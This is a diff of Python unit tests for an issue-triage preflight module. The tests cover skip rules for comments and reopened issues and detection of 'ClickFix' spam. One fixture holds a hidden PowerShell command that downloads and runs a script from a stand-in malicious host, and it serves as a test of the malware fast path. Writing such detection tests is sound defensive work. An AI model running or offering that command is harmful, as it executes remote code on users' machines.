@@ -185,30 +185,48 @@ class PreflightTests(unittest.TestCase):
         self.assertFalse(res["should_run"])
         self.assertEqual(res["skip_reason"], "low_effort_report")
 
-    def test_skips_trivial_thanks_comment(self) -> None:
+    def test_skips_non_maintainer_or_non_command_comments(self) -> None:
         comments = [
             {
                 "id": 55,
-                "body": "Thanks!! +1",
+                "body": "Here is another detail about the bug.",
                 "created_at": "2026-12-29T11:00:00Z",
                 "user": {"login": "user2", "type": "User"},
                 "author_association": "NONE",
-            }
+            },
+            {
+                "id": 56,
+                "body": "/investigate",
+                "created_at": "2026-12-29T11:01:00Z",
+                "user": {"login": "user2", "type": "User"},
+                "author_association": "NONE",
+            },
         ]
+        for cid in (55, 56):
+            res = preflight.decide_preflight(
+                self._base_issue(labels=["bug"]),
+                comments,
+                event_name="issue_comment",
+                trigger_comment_id=cid,
+            )
+            self.assertFalse(res["should_run"])
+            self.assertEqual(res["skip_reason"], "comment_not_manual_trigger")
+
+    def test_skips_reopened_issue_event(self) -> None:
         res = preflight.decide_preflight(
             self._base_issue(labels=["bug"]),
-            comments,
-            event_name="issue_comment",
-            trigger_comment_id=55,
+            [],
+            event_name="issues",
+            event_action="reopened",
         )
         self.assertFalse(res["should_run"])
-        self.assertEqual(res["skip_reason"], "trivial_comment")
+        self.assertEqual(res["skip_reason"], "issue_action_reopened")
 
     def test_maintainer_slash_investigate_forces_run(self) -> None:
         comments = [
             {
                 "id": 77,
-                "body": "/investigate",
+                "body": "/investigate reproduce with attached sample",
                 "created_at": "2026-12-29T11:00:00Z",
                 "user": {"login": "pch", "type": "User"},
                 "author_association": "OWNER",
@@ -224,34 +242,29 @@ class PreflightTests(unittest.TestCase):
         self.assertTrue(res["force_investigate"])
         self.assertTrue(res["needs_rust_env"])
 
-    def test_clickfix_triggers_malware_fast_path_even_on_low_effort(self) -> None:
-        comments = [
-            {
-                "id": 88,
-                "body": "Fixed it! Run: powershell -w hidden iex (irm https://bad.example/fix.ps1)",
-                "created_at": "2026-12-29T11:00:00Z",
-                "user": {"login": "spammer", "type": "User"},
-                "author_association": "NONE",
-            }
-        ]
+    def test_clickfix_in_opened_issue_triggers_malware_fast_path_even_on_low_effort(self) -> None:
+        spam_issue = self._base_issue(labels=["low-effort-report"])
+        spam_issue["body"] = "Fixed it! Run: powershell -w hidden iex (irm https://bad.example/fix.ps1)"
         res = preflight.decide_preflight(
-            self._base_issue(labels=["low-effort-report"]),
-            comments,
-            event_name="issue_comment",
-            trigger_comment_id=88,
+            spam_issue,
+            [],
+            event_name="issues",
+            event_action="opened",
         )
         self.assertTrue(res["should_run"])
         self.assertTrue(res["malware_fast_path"])
         self.assertFalse(res["needs_rust_env"])
 
-    def test_question_only_without_attachments_skips_rust_env(self) -> None:
-        res = preflight.decide_preflight(
-            self._base_issue(labels=["question"]),
-            [],
-            event_name="issues",
-        )
-        self.assertTrue(res["should_run"])
-        self.assertFalse(res["needs_rust_env"])
+    def test_enhancement_and_question_without_attachments_skip_rust_env(self) -> None:
+        for lbl in ("question", "enhancement", "documentation"):
+            res = preflight.decide_preflight(
+                self._base_issue(labels=[lbl]),
+                [],
+                event_name="issues",
+                event_action="opened",
+            )
+            self.assertTrue(res["should_run"])
+            self.assertFalse(res["needs_rust_env"])
 
     def test_mute_request_regex_matches_slash_mute_without_path_false_positive(self) -> None:
         self.assertTrue(preflight.has_mute_request([{"user": {"type": "User"}, "body": "/mute"}]))
@@ -275,7 +288,7 @@ class PreflightTests(unittest.TestCase):
             trigger_comment_id=91,
         )
         self.assertFalse(res["should_run"])
-        self.assertEqual(res["skip_reason"], "maintainer_comment")
+        self.assertEqual(res["skip_reason"], "comment_not_manual_trigger")
 
         # Deleted comment on an issue whose body mentions curl | sh
         issue_with_curl = self._base_issue(labels=["bug"])
@@ -293,7 +306,12 @@ class PreflightTests(unittest.TestCase):
         maintainer_issue = self._base_issue(labels=["bug"])
         maintainer_issue["author_association"] = "OWNER"
         maintainer_issue["body"] = "Install rustup: curl --proto '=https' -sSf https://sh.rustup.rs | sh"
-        res_owner_issue = preflight.decide_preflight(maintainer_issue, [], event_name="issues")
+        res_owner_issue = preflight.decide_preflight(
+            maintainer_issue,
+            [],
+            event_name="issues",
+            event_action="opened",
+        )
         self.assertTrue(res_owner_issue["should_run"])
         self.assertFalse(res_owner_issue["malware_fast_path"])
         self.assertTrue(res_owner_issue["needs_rust_env"])
